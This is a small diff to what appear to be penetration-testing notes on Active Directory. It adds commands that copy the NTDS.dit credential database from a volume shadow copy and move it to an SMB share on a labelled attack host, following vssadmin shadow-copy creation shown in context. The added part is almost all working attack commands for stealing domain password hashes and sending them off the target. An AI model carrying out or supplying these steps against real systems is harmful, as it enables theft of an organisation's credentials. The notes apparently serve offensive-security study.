@@ -70,4 +70,12 @@ net user bwilliamson
 vssadmin CREATE SHADOW /For=C:
 ```
 
-#### Copying `NTDS.dit` 
+#### Copying `NTDS.dit` from the VSS
+```bash
+cmd.exe /c copy \\?\GLOBALROOT\Device\HarddiskVolumeShadowCopy2\Windows\NTDS\NTDS.dit c:\NTDS\NTDS.dit
+```
+
+#### Transferring `NTDS.dit` to attack host
+```bash
+cmd.exe /c move C:\NTDS\NTDS.dit \\10.10.15.30\CompData
+```
